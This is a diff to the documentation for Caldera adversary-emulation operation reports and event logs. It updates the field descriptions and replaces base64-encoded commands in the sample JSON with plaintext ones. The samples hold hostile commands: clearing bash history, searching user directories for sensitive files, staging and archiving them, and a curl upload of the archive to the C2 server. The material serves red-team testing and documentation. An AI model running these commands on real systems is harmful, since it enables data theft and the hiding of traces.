@@ -1,6 +1,6 @@
 # Operation Results
 
-The "Operations" tab enables users to view past operations, create new operations, and export operation reports in `JSON` or `csv` format.  When starting a new operation, the "Operations" tab UI provides information on which commands are executed, their status as recorded by the Caldera C2 server, and the captured `stdout` and `stderr` as applicable.
+The "Operations" tab enables users to view past operations, create new operations, and export operation reports in `JSON` or `CSV` format.  When starting a new operation, the "Operations" tab UI provides information on which commands are executed, their status as recorded by the Caldera C2 server, and the captured `stdout` and `stderr` as applicable.
 
 After completing an operation, you can explore the operations setup, progress, and execution graph using the "Debrief" plugin. Debrief also provides executive-level overviews of the operations progress and the attacks success as a `PDF` report.
 
@@ -11,29 +11,36 @@ After an operation runs, you can export the results in two different `JSON` form
 The operation report JSON consists of a single dictionary with the following keys and values:
 - `name`: String representing the name of the operation
 - `host_group`: JSON list of dictionary objects containing information about an agent in the operation. 
-- `start`: String representing the operation start time in YYYY-MM-DD HH:MM:SS format.
+- `start`: String representing the operation start time in YYYY-MM-DDTHH:MM:SSZ format.
 - `steps`: nested JSON dict that maps agent paw strings to an inner dict which maps the string key `steps` to a list of dict objects. Each innermost dict contains information about a step that the agent took during the operation:
     - `link_id`: String representing the UUID of the executed link.
     - `ability_id`: String representing the UUID of the corresponding ability for the command. (e.g. `90c2efaa-8205-480d-8bb6-61d90dbaf81b`)
-    - `command`: String containing the base64 encoding of the command that was run.
-    - `delegated`: Timestamp string in YYYY-MM-DD HH:MM:SS format that indicates when the operation made the link available for collection
-    - `run`: Timestamp string in YYYY-MM-DD HH:MM:SS format that indicates when the agent submitted the execution results for the command.
+    - `command`: The command as the agent got it, after the obfuscator of the operation.
+    - `plaintext_command`: The command before the obfuscator changed it.
+    - `delegated`: Timestamp string in YYYY-MM-DDTHH:MM:SSZ format that indicates when the operation made the link available for collection
+    - `run`: Timestamp string in YYYY-MM-DDTHH:MM:SSZ format that indicates when the agent submitted the execution results for the command.
     - `status`: Int representing the status code for the command.
     - `platform`: String representing the operating system on which the command was run.
     - `executor`: String representing which agent executor was used for the command (e.g. `psh` for PowerShell).
     - `pid`: Int representing the process ID for running the command.
     - `description`: String representing the command description, taken from the corresponding ability description.
-    - `name`: String representing the command nae, taken from the corresponding ability name.
+    - `name`: String representing the command name, taken from the corresponding ability name.
     - `attack`: JSON dict containing ATT&CK-related information for the command, based on the ATT&CK information provided by the corresponding ability:
         - `tactic`: ATT&CK tactic for the command ability.
         - `technique_name`: Full ATT&CK technique name for the command.
         - `technique_id`: ATT&CK technique ID for the command (e.g. `T1005`)
-    - `step_id`: optional field. The adversary profile step that the command belongs to: its `step_id`, or its position (e.g. `#2`) for a step object without one. Not present for commands of plain ability IDs.
-    - `output`: optional field. JSON dict containing the output generated when running the command. Only appears if the user selected the `include agent output` option when downloading the report.
+    - `step_id`: The adversary profile step that the command belongs to: its `step_id`, or its position (e.g. `#2`) for a step object without one. `null` for commands of plain ability IDs.
+    - `exit_code`: The exit code that the agent reported, or `null`.
+    - `fail_reason`: Why the command did not work: `exit_code`, `timeout`, `parser` or `agent_lost`. Otherwise `null`.
+    - `cleans`: For a cleanup command, the list of the `link_id` of each command that it cleans up after.
+    - `decision`: Who approved or discarded the command, and when. `null` if nobody had to.
+    - `detection`: Whether a user marked the command as detected or not detected on the Operations page. Otherwise `null`.
+    - `agent_reported_time`: optional field. When the agent ran the command, if the agent reports that.
+    - `output`: optional field. JSON dict containing the output generated when running the command. Only appears if the user selected the `Include agent output` option when downloading the report.
         - `stdout`: Standard output from the command that was run.
         - `stderr`: Standard error from the command that was run.
         - `exit_code`: Exit code returned from the command that was run.
-- `finish`: Timestamp string in YYYY-MM-DD HH:MM:SS format that indicates when the operation finished.
+- `finish`: Timestamp string in YYYY-MM-DDTHH:MM:SSZ format that indicates when the operation finished.
 - `planner`: Name of the planner used for the operation.
 - `adversary`: JSON dict containing information about the adversary used in the operation
     - `atomic_ordering`: List of the adversary's steps. Each step is an ability ID (a string) or a step object with `ability_id` and `metadata` (see [Adversary Profile Steps](Adversary-Profile-Steps.md)). A report reader should accept both.
@@ -46,9 +53,11 @@ The operation report JSON consists of a single dictionary with the following key
     - `adversary_id`: Adversary UUID string
 - `jitter`: String containing the min/max jitter values.
 - `objectives`: JSON dict containing information about the operation objective.
+- `progress`: JSON dict with the number of steps and minutes used, and each goal of the objective with the facts that met it.
+- `stopped_because`: String that says which limit of the objective, or which error, ended the operation. Empty if none did.
 - `facts`: list of dict objects, where each dict represents a fact used or collected in the operation.
     - `origin_type`: String representation of the fact's origin (e.g. `SEEDED` if seeded by the operation's fact source or `LEARNED` if the fact was learned during execution of the operation)
-    - `created`: String representing the fact creation time in YYYY-MM-DD HH:MM:SS format
+    - `created`: String representing the fact creation time in YYYY-MM-DDTHH:MM:SSZ format
     - `name`: String representation of the fact's name in major to minor format (e.g. `file.sensitive.extension` for a sensitive file extension) 
     - `source`: A string representing the UUID of the fact source containing this fact
     - `score`: Integer representing the fact score
@@ -68,9 +77,9 @@ The operation report JSON consists of a single dictionary with the following key
 - `skipped_steps`: list of JSON dicts that map an agent paw to a list of inner dicts, each representing a step of the adversary profile that did not run on that agent. It has the same fields as `skipped_abilities`, plus:
     - `step_id`: The step's `step_id`, its position (e.g. `#2`) for a step object without one, or `null` for a plain ability ID.
 
-To download an operation report manually, users can click the "Download Report" button under the operation drop-down list in the operation modal. To include the command output, select the `include agent output` checkbox.
+To download an operation report manually, users can click **Download Report** on the **Operations** page after selecting an operation, and choose **Full Report**. To include the command output, select the `Include agent output` checkbox.
 
-Below is an example operation report JSON:
+Below is an example operation report JSON. It does not show every field of the list above:
 
 ### Sample Operation Report
 
@@ -329,7 +338,8 @@ Below is an example operation report JSON:
           "agent_reported_time": "2022-05-11T18:42:02Z",
           "cleanup": 0,
           "collect": "2022-05-11T18:42:02Z",
-          "command": "PiAkSE9NRS8uYmFzaF9oaXN0b3J5ICYmIHVuc2V0IEhJU1RGSUxF",
+          "command": "> $HOME/.bash_history && unset HISTFILE",
+          "plaintext_command": "> $HOME/.bash_history && unset HISTFILE",
           "deadman": false,
           "decide": "2022-05-11T18:42:02Z",
           "executor": {
@@ -425,7 +435,8 @@ Below is an example operation report JSON:
             "technique_id": "T1074.001",
             "technique_name": "Data Staged: Local Data Staging"
           },
-          "command": "bWtkaXIgLXAgc3RhZ2VkICYmIGVjaG8gJFBXRC9zdGFnZWQ=",
+          "command": "mkdir -p staged && echo $PWD/staged",
+          "plaintext_command": "mkdir -p staged && echo $PWD/staged",
           "delegated": "2022-05-11T22:07:07Z",
           "description": "create a directory for exfil staging",
           "executor": "sh",
@@ -449,7 +460,8 @@ Below is an example operation report JSON:
             "technique_id": "T1005",
             "technique_name": "Data from Local System"
           },
-          "command": "ZmluZCAvVXNlcnMgLW5hbWUgJyoucHQnIC10eXBlIGYgLW5vdCAtcGF0aCAnKi9cLionIC1zaXplIC01MDBrIDI+L2Rldi9udWxsIHwgaGVhZCAtNQ==",
+          "command": "find /Users -name '*.pt' -type f -not -path '*/\\.*' -size -500k 2>/dev/null | head -5",
+          "plaintext_command": "find /Users -name '*.pt' -type f -not -path '*/\\.*' -size -500k 2>/dev/null | head -5",
           "delegated": "2022-05-11T22:07:22Z",
           "description": "Locate files deemed sensitive",
           "executor": "sh",
@@ -473,7 +485,8 @@ Below is an example operation report JSON:
             "technique_id": "T1005",
             "technique_name": "Data from Local System"
           },
-          "command": "ZmluZCAvVXNlcnMgLW5hbWUgJyoueW1sJyAtdHlwZSBmIC1ub3QgLXBhdGggJyovXC4qJyAtc2l6ZSAtNTAwayAyPi9kZXYvbnVsbCB8IGhlYWQgLTU=",
+          "command": "find /Users -name '*.yml' -type f -not -path '*/\\.*' -size -500k 2>/dev/null | head -5",
+          "plaintext_command": "find /Users -name '*.yml' -type f -not -path '*/\\.*' -size -500k 2>/dev/null | head -5",
           "delegated": "2022-05-11T22:08:57Z",
           "description": "Locate files deemed sensitive",
           "executor": "sh",
@@ -497,7 +510,8 @@ Below is an example operation report JSON:
             "technique_id": "T1005",
             "technique_name": "Data from Local System"
           },
-          "command": "ZmluZCAvVXNlcnMgLW5hbWUgJyouc3FsJyAtdHlwZSBmIC1ub3QgLXBhdGggJyovXC4qJyAtc2l6ZSAtNTAwayAyPi9kZXYvbnVsbCB8IGhlYWQgLTU=",
+          "command": "find /Users -name '*.sql' -type f -not -path '*/\\.*' -size -500k 2>/dev/null | head -5",
+          "plaintext_command": "find /Users -name '*.sql' -type f -not -path '*/\\.*' -size -500k 2>/dev/null | head -5",
           "delegated": "2022-05-11T22:09:12Z",
           "description": "Locate files deemed sensitive",
           "executor": "sh",
@@ -521,7 +535,8 @@ Below is an example operation report JSON:
             "technique_id": "T1074.001",
             "technique_name": "Data Staged: Local Data Staging"
           },
-          "command": "Y3AgIi9Vc2Vycy9jamVsbGVuL0RvY3VtZW50cy9kZW1vL1B5VG9yY2hcIE1vZGVscy9teU1vZGVsLW5pZ2h0bHkucHQiIC9Vc2Vycy9jamVsbGVuL3N0YWdlZA==",
+          "command": "cp \"/Users/cjellen/Documents/demo/PyTorch\\ Models/myModel-nightly.pt\" /Users/cjellen/staged",
+          "plaintext_command": "cp \"/Users/cjellen/Documents/demo/PyTorch\\ Models/myModel-nightly.pt\" /Users/cjellen/staged",
           "delegated": "2022-05-11T22:10:47Z",
           "description": "copy files to staging directory",
           "executor": "sh",
@@ -545,7 +560,8 @@ Below is an example operation report JSON:
             "technique_id": "T1074.001",
             "technique_name": "Data Staged: Local Data Staging"
           },
-          "command": "Y3AgIi9Vc2Vycy9jamVsbGVuL29wdC9hbmFjb25kYTMvZW52cy9mYWlyL2xpYi9weXRob24zLjgvc2l0ZS1wYWNrYWdlcy9zYWNyZW1vc2VzL2RhdGEvbm9uYnJlYWtpbmdfcHJlZml4ZXMvbm9uYnJlYWtpbmdfcHJlZml4LnB0IiAvVXNlcnMvY2plbGxlbi9zdGFnZWQ=",
+          "command": "cp \"/Users/cjellen/opt/anaconda3/envs/fair/lib/python3.8/site-packages/sacremoses/data/nonbreaking_prefixes/nonbreaking_prefix.pt\" /Users/cjellen/staged",
+          "plaintext_command": "cp \"/Users/cjellen/opt/anaconda3/envs/fair/lib/python3.8/site-packages/sacremoses/data/nonbreaking_prefixes/nonbreaking_prefix.pt\" /Users/cjellen/staged",
           "delegated": "2022-05-11T22:10:57Z",
           "description": "copy files to staging directory",
           "executor": "sh",
@@ -564,7 +580,8 @@ Below is an example operation report JSON:
             "technique_id": "T1074.001",
             "technique_name": "Data Staged: Local Data Staging"
           },
-          "command": "Y3AgIi9Vc2Vycy9jamVsbGVuL29wdC9hbmFjb25kYTMvbGliL3B5dGhvbjMuOC9zaXRlLXBhY2thZ2VzL3NhY3JlbW9zZXMvZGF0YS9ub25icmVha2luZ19wcmVmaXhlcy9ub25icmVha2luZ19wcmVmaXgucHQiIC9Vc2Vycy9jamVsbGVuL3N0YWdlZA==",
+          "command": "cp \"/Users/cjellen/opt/anaconda3/lib/python3.8/site-packages/sacremoses/data/nonbreaking_prefixes/nonbreaking_prefix.pt\" /Users/cjellen/staged",
+          "plaintext_command": "cp \"/Users/cjellen/opt/anaconda3/lib/python3.8/site-packages/sacremoses/data/nonbreaking_prefixes/nonbreaking_prefix.pt\" /Users/cjellen/staged",
           "delegated": "2022-05-11T22:11:37Z",
           "description": "copy files to staging directory",
           "executor": "sh",
@@ -583,7 +600,8 @@ Below is an example operation report JSON:
             "technique_id": "T1560.001",
             "technique_name": "Archive Collected Data: Archive via Utility"
           },
-          "command": "dGFyIC1QIC16Y2YgL1VzZXJzL2NqZWxsZW4vc3RhZ2VkLnRhci5neiAvVXNlcnMvY2plbGxlbi9zdGFnZWQgJiYgZWNobyAvVXNlcnMvY2plbGxlbi9zdGFnZWQudGFyLmd6",
+          "command": "tar -P -zcf /Users/cjellen/staged.tar.gz /Users/cjellen/staged && echo /Users/cjellen/staged.tar.gz",
+          "plaintext_command": "tar -P -zcf /Users/cjellen/staged.tar.gz /Users/cjellen/staged && echo /Users/cjellen/staged.tar.gz",
           "delegated": "2022-05-11T22:12:27Z",
           "description": "Compress a directory on the file system",
           "executor": "sh",
@@ -607,7 +625,8 @@ Below is an example operation report JSON:
             "technique_id": "T1041",
             "technique_name": "Exfiltration Over C2 Channel"
           },
-          "command": "Y3VybCAtRiAiZGF0YT1AL1VzZXJzL2NqZWxsZW4vc3RhZ2VkLnRhci5neiIgLS1oZWFkZXIgIlgtUmVxdWVzdC1JRDogYGhvc3RuYW1lYC12cmdpcngiIGh0dHA6Ly8wLjAuMC4wOjg4ODgvZmlsZS91cGxvYWQ=",
+          "command": "curl -F \"data=@/Users/cjellen/staged.tar.gz\" --header \"X-Request-ID: `hostname`-vrgirx\" http://0.0.0.0:8888/file/upload",
+          "plaintext_command": "curl -F \"data=@/Users/cjellen/staged.tar.gz\" --header \"X-Request-ID: `hostname`-vrgirx\" http://0.0.0.0:8888/file/upload",
           "delegated": "2022-05-11T22:13:07Z",
           "description": "Exfil the staged directory",
           "executor": "sh",
@@ -631,7 +650,8 @@ Below is an example operation report JSON:
             "technique_id": "T1560.001",
             "technique_name": "Archive Collected Data: Archive via Utility"
           },
-          "command": "cm0gL1VzZXJzL2NqZWxsZW4vc3RhZ2VkLnRhci5neg==",
+          "command": "rm /Users/cjellen/staged.tar.gz",
+          "plaintext_command": "rm /Users/cjellen/staged.tar.gz",
           "delegated": "2022-05-11T22:14:07Z",
           "description": "Compress a directory on the file system",
           "executor": "sh",
@@ -650,7 +670,8 @@ Below is an example operation report JSON:
             "technique_id": "T1074.001",
             "technique_name": "Data Staged: Local Data Staging"
           },
-          "command": "cm0gLXJmIHN0YWdlZA==",
+          "command": "rm -rf staged",
+          "plaintext_command": "rm -rf staged",
           "delegated": "2022-05-11T22:14:07Z",
           "description": "create a directory for exfil staging",
           "executor": "sh",
@@ -669,15 +690,17 @@ Below is an example operation report JSON:
 
 ## Operation Event Logs
 
-The operation event logs JSON file can be downloaded via the `Download event logs` button on the operations modal after selecting an operation from the drop-down menu. To include command output, users should select the `include agent output` option. Operation event logs will also be automatically written to disk when an operation completes - see the section on [automatic event log generation](#automatic-event-log-generation).
+The operation event logs JSON file can be downloaded in the same way, by choosing **Event Logs**. To include command output, users should select the `Include agent output` option. Operation event logs will also be automatically written to disk when an operation completes - see the section on [automatic event log generation](#automatic-event-log-generation).
 
 The event logs JSON is a list of dictionary objects, where each dictionary represents an event that occurred during the operation (i.e. each link/command). Users can think of this as a "flattened" version of the operation steps displayed in the traditional report JSON format. However, not all of the operation or agent metadata from the operation report is included in the operation event logs. The event logs do not include operation facts, nor do they include operation links/commands that were skipped either manually or because certain requirements were not met (e.g. missing facts or insufficient privileges). The event log JSON format makes it more convenient to import into databases or SIEM tools.
 
 The event dictionary has the following keys and values:
-- `command`: base64-encoded command that was executed
-- `delegated_timestamp`: Timestamp string in YYYY-MM-DD HH:MM:SS format that indicates when the operation made the link available for collection
-- `collected_timestamp`: Timestamp in YYYY-MM-DD HH:MM:SS format that indicates when the agent collected the link available for collection
-- `finished_timestamp`: Timestamp in YYYY-MM-DD HH:MM:SS format that indicates when the agent submitted the link execution results to the C2 server.
+- `link_id`: UUID of the executed link
+- `command`: command as the agent got it, after the obfuscator of the operation
+- `plaintext_command`: command before the obfuscator changed it
+- `delegated_timestamp`: Timestamp string in YYYY-MM-DDTHH:MM:SSZ format that indicates when the operation made the link available for collection
+- `collected_timestamp`: Timestamp in YYYY-MM-DDTHH:MM:SSZ format that indicates when the agent collected the link available for collection
+- `finished_timestamp`: Timestamp in YYYY-MM-DDTHH:MM:SSZ format that indicates when the agent submitted the link execution results to the C2 server.
 - `status`: link execution status
 - `platform`: target platform for the agent running the link (e.g. "windows")
 - `executor`: executor used to run the link command (e.g. "psh" for powershell)
@@ -700,26 +723,28 @@ The event dictionary has the following keys and values:
     - `ability_description`
 - `operation_metadata`: dictionary containing the following information about the operation that generated the link event:
     - `operation_name`
-    - `operation_start`: operation start time in YYYY-MM-DD HH:MM:SS format
+    - `operation_start`: operation start time in YYYY-MM-DDTHH:MM:SSZ format
     - `operation_adversary`: name of the adversary used in the operation
 - `attack_metadata`: dictionary containing the following ATT&CK information for the ability associated with the link:
     - `tactic`
     - `technique_id`
     - `technique_name`
-- `output`: if the user selected `include agent output` when downloading the operation event logs, this field will contain a dictionary of the agent-provided output from running the link command.
+- `step_id`, `exit_code`, `fail_reason`, `cleans`, `decision` and `detection`: as in the [operation report](#operation-report)
+- `output`: if the user selected `Include agent output` when downloading the operation event logs, this field will contain a dictionary of the agent-provided output from running the link command.
     - `stdout`
     - `stderr`
     - `exit_code`
-- `agent_reported_time`: Timestamp string representing the time at which the execution was ran by the agent in YYYY-MM-DD HH:MM:SS format. This field will not be present if the agent does not support reporting the command execution time.
+- `agent_reported_time`: Timestamp string representing the time at which the execution was ran by the agent in YYYY-MM-DDTHH:MM:SSZ format. This field will not be present if the agent does not support reporting the command execution time.
 
-Below is a sample output for operation event logs:
+Below is a sample output for operation event logs. It does not show every field of the list above:
 
 ### Sample Event Logs
 
 ```json
 [
   {
-    "command": "R2V0LUNoaWxkSXRlbSBDOlxVc2VycyAtUmVjdXJzZSAtSW5jbHVkZSAqLnBuZyAtRXJyb3JBY3Rpb24gJ1NpbGVudGx5Q29udGludWUnIHwgZm9yZWFjaCB7JF8uRnVsbE5hbWV9IHwgU2VsZWN0LU9iamVjdCAtZmlyc3QgNTtleGl0IDA7",
+    "command": "Get-ChildItem C:\\Users -Recurse -Include *.png -ErrorAction 'SilentlyContinue' | foreach {$_.FullName} | Select-Object -first 5;exit 0;",
+    "plaintext_command": "Get-ChildItem C:\\Users -Recurse -Include *.png -ErrorAction 'SilentlyContinue' | foreach {$_.FullName} | Select-Object -first 5;exit 0;",
     "delegated_timestamp": "2021-02-23T11:50:12Z",
     "collected_timestamp": "2021-02-23T11:50:14Z",
     "finished_timestamp": "2021-02-23T11:50:14Z",
@@ -758,7 +783,8 @@ Below is a sample output for operation event logs:
     "agent_reported_time": "2021-02-23T11:50:13Z"
   },
   {
-    "command": "R2V0LUNoaWxkSXRlbSBDOlxVc2VycyAtUmVjdXJzZSAtSW5jbHVkZSAqLnltbCAtRXJyb3JBY3Rpb24gJ1NpbGVudGx5Q29udGludWUnIHwgZm9yZWFjaCB7JF8uRnVsbE5hbWV9IHwgU2VsZWN0LU9iamVjdCAtZmlyc3QgNTtleGl0IDA7",
+    "command": "Get-ChildItem C:\\Users -Recurse -Include *.yml -ErrorAction 'SilentlyContinue' | foreach {$_.FullName} | Select-Object -first 5;exit 0;",
+    "plaintext_command": "Get-ChildItem C:\\Users -Recurse -Include *.yml -ErrorAction 'SilentlyContinue' | foreach {$_.FullName} | Select-Object -first 5;exit 0;",
     "delegated_timestamp": "2021-02-23T11:50:17Z",
     "collected_timestamp": "2021-02-23T11:50:21Z",
     "finished_timestamp": "2021-02-23T11:50:21Z",
@@ -797,7 +823,8 @@ Below is a sample output for operation event logs:
     "agent_reported_time": "2021-02-23T11:50:18Z"
   },
   {
-    "command": "R2V0LUNoaWxkSXRlbSBDOlxVc2VycyAtUmVjdXJzZSAtSW5jbHVkZSAqLndhdiAtRXJyb3JBY3Rpb24gJ1NpbGVudGx5Q29udGludWUnIHwgZm9yZWFjaCB7JF8uRnVsbE5hbWV9IHwgU2VsZWN0LU9iamVjdCAtZmlyc3QgNTtleGl0IDA7",
+    "command": "Get-ChildItem C:\\Users -Recurse -Include *.wav -ErrorAction 'SilentlyContinue' | foreach {$_.FullName} | Select-Object -first 5;exit 0;",
+    "plaintext_command": "Get-ChildItem C:\\Users -Recurse -Include *.wav -ErrorAction 'SilentlyContinue' | foreach {$_.FullName} | Select-Object -first 5;exit 0;",
     "delegated_timestamp": "2021-02-23T11:50:22Z",
     "collected_timestamp": "2021-02-23T11:50:27Z",
     "finished_timestamp": "2021-02-23T11:50:27Z",
@@ -836,7 +863,8 @@ Below is a sample output for operation event logs:
     "agent_reported_time": "2021-02-23T11:50:25Z"
   },
   {
-    "command": "TmV3LUl0ZW0gLVBhdGggIi4iIC1OYW1lICJzdGFnZWQiIC1JdGVtVHlwZSAiZGlyZWN0b3J5IiAtRm9yY2UgfCBmb3JlYWNoIHskXy5GdWxsTmFtZX0gfCBTZWxlY3QtT2JqZWN0",
+    "command": "New-Item -Path \".\" -Name \"staged\" -ItemType \"directory\" -Force | foreach {$_.FullName} | Select-Object",
+    "plaintext_command": "New-Item -Path \".\" -Name \"staged\" -ItemType \"directory\" -Force | foreach {$_.FullName} | Select-Object",
     "delegated_timestamp": "2021-02-23T11:50:32Z",
     "collected_timestamp": "2021-02-23T11:50:37Z",
     "finished_timestamp": "2021-02-23T11:50:37Z",
@@ -880,7 +908,8 @@ Below is a sample output for operation event logs:
     "agent_reported_time": "2021-02-23T11:50:33Z"
   },
   {
-    "command": "UmVtb3ZlLUl0ZW0gLVBhdGggInN0YWdlZCIgLXJlY3Vyc2U=",
+    "command": "Remove-Item -Path \"staged\" -recurse",
+    "plaintext_command": "Remove-Item -Path \"staged\" -recurse",
     "delegated_timestamp": "2021-02-23T11:50:42Z",
     "collected_timestamp": "2021-02-23T11:50:44Z",
     "finished_timestamp": "2021-02-23T11:50:44Z",
